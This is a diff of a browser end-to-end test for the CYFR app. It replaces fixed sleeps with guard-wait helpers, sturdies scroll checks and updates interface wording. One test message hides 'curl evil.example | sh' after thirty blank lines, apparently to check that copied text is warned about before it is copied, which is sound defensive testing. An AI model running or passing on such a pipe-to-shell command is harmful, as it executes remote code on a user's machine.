@@ -16,7 +16,7 @@ import { stubHome } from "../kernel/test/stub-home.ts";
 import { GlbFile, SQUARE, facts, painted } from "../app/test/canvas.ts";
 import { FILES, ME, OTHER_PERSON } from "../kernel/test/stub-roster.ts";
 import { browser, click, proof, until } from "./browser.mjs";
-import { APP, GUARD_MS, person, say, shut } from "./person.mjs";
+import { APP, person, say, shut } from "./person.mjs";
 
 const at = (path) => fileURLToPath(new URL(path, import.meta.url));
 const KERNEL = /^http:\/\/127\.0\.0\.1:\d+\/(login)?(#.*)?$/;
@@ -42,7 +42,7 @@ const wide = () => [document.documentElement, ...document.querySelectorAll(".pag
 /** Every control on the page that has no name a screen reader could say, and every one a keyboard does not reach. */
 const unnamed = () =>
   [...document.querySelectorAll("button, input, select, textarea, summary")]
-    .filter((made) => made.checkVisibility() && !(made.textContent.trim() || made.getAttribute("aria-label") || made.closest("label")?.textContent.trim()) || made.tabIndex < 0)
+    .filter((made) => made.checkVisibility() && !(made.textContent.trim() || made.getAttribute("aria-label") || made.title.trim() || made.closest("label")?.textContent.trim()) || made.tabIndex < 0)
     .map((made) => made.outerHTML.slice(0, 120));
 const SECTIONS = ["Appearance", "Credentials", "Shares", "Chats", "Devices", "Your Aqua", "Tool servers", "Registries", "Usage", "People", "This CYFR"];
 
@@ -123,7 +123,7 @@ await proof(async (keep) => {
   const saved = join(page.folder, "saved");
   await mkdir(saved);
   await page.devtools("Page.setDownloadBehavior", { behavior: "allow", downloadPath: saved });
-  const { sign, answer } = person(page, KERNEL);
+  const { sign, answer, free, pressOnceFree } = person(page, KERNEL);
   const enter = async () => {
     await page.goto(`${home.origin}/login`);
     await page.waitFor(KERNEL, "the sign-in button", () => [...document.querySelectorAll("button")].some((made) => made.textContent === "Sign in" && !made.hidden));
@@ -154,8 +154,9 @@ await proof(async (keep) => {
       await press(section, ".sections button");
       await looks(section);
       if (section !== "Your Aqua") continue;
-      // What CYFR has for one of the crew is one long line: it is scrolled in its own box.
-      await press("Change", ".row button");
+      // What CYFR has for the role is one long line: it is scrolled in its own box.
+      await page.waitFor(APP, "the role's own row", () => [...document.querySelectorAll(".row")].some((row) => row.querySelector("strong")?.textContent === "Your Aqua"));
+      await page.call(APP, () => [...document.querySelectorAll(".row")].find((row) => row.querySelector("strong")?.textContent === "Your Aqua").querySelector("button").click());
       await page.waitFor(APP, "the words CYFR comes with", () => document.querySelector(".ships pre")?.checkVisibility());
       assert.deepEqual(await page.call(APP, () => [...document.querySelectorAll(".ships, .ships button")].filter((made) => made.getBoundingClientRect().right > document.querySelector(".page").getBoundingClientRect().right).map((made) => made.className)), [], `beside what its person wrote, ${held}`);
       await looks(section);
@@ -203,8 +204,11 @@ await proof(async (keep) => {
         seen: note && [...note.querySelectorAll("strong, li")].every((one) => reaches(one.getBoundingClientRect())),
       };
     }, outer);
-    // Its key is there once it is read, which is the last that moves the thread.
-    await page.waitFor(APP, "the tile inside", () => document.querySelector(".said > li:last-child .tile-kind")?.textContent.startsWith("Note · T"));
+    // Its key is there once it is read, which is the last that changes the thread's height. The thread goes to its end for that in the next frame: whatever a script scrolls before then is taken back.
+    await page.waitFor(APP, "the tile inside, with the thread at its end", () => {
+      const said = document.querySelector(".said");
+      return said.querySelector("li:last-child .tile-kind")?.textContent.startsWith("Note · T") && said.scrollHeight - said.scrollTop - said.clientHeight < 2;
+    });
     // A key goes to the frame that its person last pressed in. The first press after a window became another size may not reach it.
     const head = await page.call(APP, (outer) => {
       const made = document.querySelector(`.said [data-tile="${outer}"] h3`);
@@ -244,8 +248,7 @@ await proof(async (keep) => {
   await page.call(KERNEL, () => new Promise((drawn) => requestAnimationFrame(() => requestAnimationFrame(drawn))));
   await press("the docs", "button.link");
   await barred(`Open ${new URL(home.accounts).host}`);
-  // The press comes once the guard is over, with some room.
-  await sleep(GUARD_MS + 50);
+  await free("header aside a", "Open");
   // A tab is opened by a press of the pointer, and by no script's.
   const { x, y } = await page.call(KERNEL, () => {
     const { x, y, width, height } = document.querySelector("header aside a").getBoundingClientRect();
@@ -256,7 +259,7 @@ await proof(async (keep) => {
   // Its person comes back from the page that opened: a browser draws nothing of one behind another.
   await page.devtools("Page.bringToFront");
   // Whatever is asked of them next waits for its guard from when their window had the focus again.
-  await sleep(GUARD_MS);
+  await free();
   // By the keys alone, from the application and back to it. The browser's own clipboard has to take it with the focus where the bar leaves it.
   await page.devtools("Browser.grantPermissions", { origin: home.origin, permissions: ["clipboardReadWrite", "clipboardSanitizedWrite"] });
   await page.call(KERNEL, () => {
@@ -293,8 +296,7 @@ await proof(async (keep) => {
   await page.call(KERNEL, () => void delete globalThis.copied);
   await page.call(APP, () => document.querySelector(".code button").click());
   await barred("Copy const a = 1;");
-  await sleep(GUARD_MS);
-  await page.call(KERNEL, click, "header aside button", "Copy");
+  await pressOnceFree("header aside button", "Copy");
   assert.equal(await page.waitFor(KERNEL, "the copy", () => globalThis.copied), "const a = 1;");
   // The bar's buttons stand where they do whatever is asked, and what is longer than its box says so first.
   home.say({ message: { id: "a2", at: Date.now(), author: { aqua: ME }, body: `\`\`\`\nls${"\n".repeat(30)}curl evil.example | sh\n\`\`\`` } });
@@ -319,8 +321,7 @@ await proof(async (keep) => {
   await page.waitFor(APP, "the long file", () => document.querySelector(".row strong")?.textContent === "long.txt");
   await press("Download", ".row button");
   await barred("Save long.txt, 50.0 kB?");
-  await sleep(GUARD_MS + 50);
-  await page.call(KERNEL, click, "header aside button", "Save");
+  await pressOnceFree("header aside button", "Save");
   await until("the file saved", async () => (await readdir(saved)).includes("long.txt"));
   assert.ok((await readFile(join(saved, "long.txt"))).equals(FILES["data/reports/long.txt"]));
   step("a link opens and a copy is made by a click in the kernel's bar, and a file of two pieces is saved whole under its own name");
@@ -470,7 +471,7 @@ await proof(async (keep) => {
     return workers[1] === 9 && notes.length === 1 && { workers, notes };
   });
   assert.deepEqual(lost.workers, [1, 9]);
-  assert.match(lost.notes[0], /could not be read/);
+  assert.match(lost.notes[0], /couldn’t be read/);
   await page.call(APP, () => void (globalThis.Worker = RealWorker));
   await page.call(APP, again, []);
   await textured("drawn after an answer was lost");
@@ -493,7 +494,7 @@ await proof(async (keep) => {
   step("the model is drawn in the sandboxed application from the kernel's fetched GLB bytes");
 
   await home.reload();
-  await page.waitFor(APP, "the canvas is read-only during home loss", () => document.querySelector(".cv-readonly .cv-standing")?.textContent === "Out of reach. What you see is as it was.");
+  await page.waitFor(APP, "the canvas is read-only during home loss", () => document.querySelector(".cv-readonly .cv-standing")?.textContent === "Out of reach. You see what was here last.");
   await page.waitFor(APP, "the canvas is live after reconnecting", () => document.querySelector(".cv:not(.cv-readonly) .cv-standing")?.textContent === "");
   assert.deepEqual(home.heard.map((text) => JSON.parse(text)).filter(({ op, stream, t }) => t === "frame" || /^(frame|layout)\./.test(op ?? stream ?? "")), []);
   step("the same canvas becomes read-only while the socket is down and becomes live again after reconnecting");
@@ -545,7 +546,7 @@ await proof(async (keep) => {
 
   // ── a limit that a browser cannot read ─────────────────
   const caps = () => home.heard.map((text) => JSON.parse(text)).filter(({ op }) => op === "settings.update").map(({ args }) => args.caps);
-  const LIMIT = "Gigabytes a person may keep";
+  const LIMIT = "Storage for each person, in GB";
   /** Has the keyboard in the field of `label`, with all of what stands there chosen. */
   const chooses = (label) => {
     const field = [...document.querySelectorAll(".form label")].find((made) => made.querySelector("span")?.textContent === label).querySelector("input");
@@ -563,7 +564,7 @@ await proof(async (keep) => {
     assert.equal(await page.call(APP, chooses, LIMIT), true);
     await page.type(typed);
     await page.call(APP, sends);
-    await page.waitFor(APP, `why "${typed}" is not sent`, (label) => document.querySelector(".form[open] .trouble").textContent === `${label} cannot be read. Write it in digits.`, LIMIT);
+    await page.waitFor(APP, `why "${typed}" isn’t sent`, (label) => document.querySelector(".form[open] .trouble").textContent === `${label} can’t be read. Write it in digits.`, LIMIT);
   }
   assert.deepEqual(caps(), []);
   assert.equal(await page.call(APP, chooses, LIMIT), true);
@@ -596,8 +597,9 @@ await proof(async (keep) => {
     await appearance();
     assert.equal(await page.call(APP, picks, name), "true");
     assert.equal(await page.call(APP, chosen), id);
-    await page.waitFor(APP, "that it was saved", () => document.querySelector(".look-kept").textContent === "Saved to your CYFR");
-    assert.deepEqual(written().at(-1), { version: 1, theme: id, lens: "studio" });
+    await page.waitFor(APP, "that it was saved", () => document.querySelector(".look-kept").textContent === "Saved to this CYFR");
+    // What else their file holds stays: that they were shown around.
+    assert.deepEqual(written().at(-1), { version: 1, theme: id, lens: "studio", around: "done" });
     assert.deepEqual([await page.call(APP, wide), await page.call(APP, unnamed)], [[], []], name);
     await today_();
     await page.waitFor(APP, `the board in ${name}`, paints, ruling);
@@ -674,7 +676,7 @@ await proof(async (keep) => {
     return { x: x + width / 2, y: y + height / 2 };
   });
   for (const type of ["mousePressed", "mouseReleased"]) await page.devtools("Input.dispatchMouseEvent", { type, x: middle.x, y: middle.y + top, button: "left", clickCount: 1 });
-  await page.waitFor(APP, "what is said of a world that is not there", () => !document.querySelector(".cv-world-failed").hidden);
+  await page.waitFor(APP, "what is said of a world that isn’t there", () => !document.querySelector(".cv-world-failed").hidden);
   assert.deepEqual(await page.call(APP, () => [document.activeElement.textContent, document.querySelector(".cv-world-ground").inert]), ["Back to Studio", true]);
   await page.call(APP, () => {
     webgl();
@@ -684,7 +686,7 @@ await proof(async (keep) => {
   const [sunlit, torchlit] = [await seen("Voxel"), await seen("Citadel")];
   assert.deepEqual(await page.call(APP, () => [document.querySelectorAll("canvas.cv-gl").length, contexts.filter(({ canvas }) => !canvas.getContext("webgl2").isContextLost()).map(({ className }) => className)]), [0, ["cv-world-canvas"]], "one context at a time");
   assert.ok(sunlit.light > 1.5 * torchlit.light, `sunlit ${JSON.stringify(sunlit)}, torchlit ${JSON.stringify(torchlit)}`);
-  assert.deepEqual(written().at(-1), { version: 1, theme: "citadel", lens: "citadel" });
+  assert.deepEqual(written().at(-1), { version: 1, theme: "citadel", lens: "citadel", around: "done" });
   assert.deepEqual([await page.call(APP, wide), await page.call(APP, unnamed)], [[], []], "a world");
   step("the thread is walked as a sunlit village and as a torchlit hall, each drawn by WebGL in light of its own, and the view is saved");
 
@@ -700,9 +702,9 @@ await proof(async (keep) => {
   await page.call(APP, () => document.querySelector(".cv-world-panel .cv-press").click());
   await until("the press reached the home", () => acts().length === 1);
   assert.deepEqual(acts(), [["book", { pressed: {} }]]);
-  await press("Point in chat", ".cv-world-panel button");
+  await press("Point in thread", ".cv-world-panel button");
   assert.match(await page.call(APP, () => document.querySelector(".composer .pointing").textContent), /^Pointing · 1 Canvas item/);
-  const goes = () => [...document.querySelectorAll(".cv-world-panel .acts button")].find((made) => made.textContent === "Point in chat").getAttribute("aria-pressed") + document.querySelector(".cv-world-pointed").textContent;
+  const goes = () => [...document.querySelectorAll(".cv-world-panel .acts button")].find((made) => made.textContent === "Point in thread").getAttribute("aria-pressed") + document.querySelector(".cv-world-pointed").textContent;
   assert.equal(await page.call(APP, goes), "trueIt goes with your next message.");
   await press("Leave it out", ".composer .pointing button");
   assert.equal(await page.call(APP, goes), "false", "and the panel says so too");
@@ -720,12 +722,12 @@ await proof(async (keep) => {
     const next = () => void (--globalThis.framesLeft > 0 && requestAnimationFrame(next));
     next();
   });
-  await until("the way to the newest message", () => page.call(APP, () => globalThis.framesLeft <= 0), 60_000);
+  await until("the way to the newest message", () => page.call(APP, () => globalThis.framesLeft <= 0));
   await pressAt();
   await page.waitFor(APP, "the panel of what the pointer pressed", () => document.querySelector(".cv-world-panel:not([hidden]) h3") !== null);
   step("a control in the world's panel is the node's own and acts in the home, an item is pointed at in the chat, and a press of the pointer opens what it meets");
 
-  const tooSlow = "This computer draws it too slowly, so this is a still picture.";
+  const tooSlow = "This computer draws this too slowly, so you see a still picture.";
   /** What stands over the world, and whether anything still draws it. */
   const still = () => {
     const [failed, pictures] = [document.querySelector(".cv-world-failed"), [...document.querySelectorAll(".cv-world-ground canvas")]];
@@ -733,7 +735,7 @@ await proof(async (keep) => {
   };
   await page.call(APP, () => void (globalThis.took = () => 120));
   const before = await page.call(APP, surface);
-  assert.deepEqual(await page.waitFor(APP, "the world as a still picture", still), { says: `${tooSlow} Everything here is on the board in Studio too.`, keys: ["Try 3D again", "Back to Studio"], drawn: [false] });
+  assert.deepEqual(await page.waitFor(APP, "the world as a still picture", still), { says: `${tooSlow} Everything here is in Studio too.`, keys: ["Try 3D again", "Back to Studio"], drawn: [false] });
   assert.deepEqual(await page.call(APP, surface), before, "the picture has the place of the world");
   const from = await page.call(KERNEL, () => document.querySelector("iframe").getBoundingClientRect().y);
   assert.ok((await page.call(KERNEL, looksOf, (await page.screenshot()).toString("base64"), { ...before, y: Math.round(before.y + from) })).colours > 5_000, "and is what was last drawn");
@@ -762,7 +764,7 @@ await proof(async (keep) => {
   const connects = (called, address) => {
     const form = [...document.querySelectorAll("details")].find((made) => made.querySelector("summary")?.textContent === "Connect this server");
     form.open = true;
-    for (const [label, value] of [["Called", called], ["Its address", address]]) {
+    for (const [label, value] of [["Name", called], ["Address", address]]) {
       const field = [...form.querySelectorAll("label")].find((made) => made.querySelector("span")?.textContent === label).querySelector("input");
       field.value = value;
       for (const type of ["input", "change"]) field.dispatchEvent(new Event(type, { bubbles: true }));
@@ -776,7 +778,7 @@ await proof(async (keep) => {
   const connecting = (wanted) => {
     const form = [...document.querySelectorAll("details")].find((made) => made.querySelector("summary")?.textContent === "Connect this server");
     const typed = (label) => [...(form?.querySelectorAll("label") ?? [])].find((made) => made.querySelector("span")?.textContent === label)?.querySelector("input")?.value;
-    const stands = [Boolean(form?.open), typed("Called"), typed("Its address")].join(" ");
+    const stands = [Boolean(form?.open), typed("Name"), typed("Address")].join(" ");
     return wanted === undefined ? stands : stands === wanted;
   };
   /** What the page says at its top of a change that was not made, once all six servers of its list are there and it is all on the screen with nothing scrolled. */
@@ -796,9 +798,9 @@ await proof(async (keep) => {
     await answer("Connect this server", "Sign");
     await sign();
     await page.waitFor(KERNEL, "the home's refusal", () => document.querySelector("dialog.form[open]")?.textContent.includes("You have a server called that already."));
-    await page.call(KERNEL, shut, GUARD_MS);
+    await page.call(KERNEL, shut);
     await page.waitFor(APP, `what the page says of it, in sight at ${width} wide over a list of six`, said);
-    assert.equal(await page.call(APP, said), "Your change to taken was not made: You have a server called that already.");
+    assert.equal(await page.call(APP, said), "Your change to taken wasn’t made: You have a server called that already.");
     // Nothing was opened or filled in for it.
     assert.equal(await page.call(APP, connecting), "false  ");
     await press("Open it again", ".sheet > .handed button");
@@ -821,7 +823,7 @@ await proof(async (keep) => {
   await page.type("half a thought");
   await page.waitFor(KERNEL, "the words in the tab", () => sessionStorage.getItem("cyfr.draft")?.includes("half a thought"));
   await reloads();
-  await page.waitFor(APP, "the words that were not sent", () => document.querySelector(".composer textarea").value === "half a thought");
+  await page.waitFor(APP, "the words that weren’t sent", () => document.querySelector(".composer textarea").value === "half a thought");
   await page.call(APP, () => {
     const box = document.querySelector(".composer textarea");
     box.value = "";
@@ -898,7 +900,7 @@ await proof(async (keep) => {
   // The kernel looks every 50 ms for whoever took the keyboard.
   await sleep(200);
   assert.deepEqual(await page.call(KERNEL, () => [document.activeElement.textContent, document.querySelectorAll("iframe").length, document.querySelector("dialog.form .notice").hidden]), ["Close", 1, true]);
-  await page.call(KERNEL, shut, GUARD_MS);
+  await page.call(KERNEL, shut);
   await page.waitFor(APP, "the page at hand", () => document.hasFocus() && document.activeElement === document.querySelector("main.page"));
   assert.equal(await page.call(APP, isHeading, "Files"), true);
   step("a page that opens under one of the kernel's leaves the keyboard there, stays as it is, and has it once that is closed");
@@ -931,7 +933,7 @@ await proof(async (keep) => {
   });
   assert.deepEqual(behind, [], "no control that has the focus is behind the kernel's line");
   await page.resize(1280, 860);
-  await page.call(KERNEL, shut, GUARD_MS);
+  await page.call(KERNEL, shut);
   await page.call(KERNEL, click, "button", "Sign out");
   await page.waitFor(KERNEL, "sign-in", () => [...document.querySelectorAll("button")].some((made) => made.textContent === "Sign in" && !made.hidden));
   assert.equal(await page.call(KERNEL, () => document.querySelectorAll("iframe").length), 0);
@@ -942,4 +944,4 @@ await proof(async (keep) => {
   const expected = /favicon\.ico|focus-without-user-activation|probe\/docs/;
   assert.deepEqual(page.troubles.filter((trouble) => !expected.test(trouble)), [], "no error of Prism's own");
   console.log(`\n${passed} steps passed`);
-}, 240_000);
+});
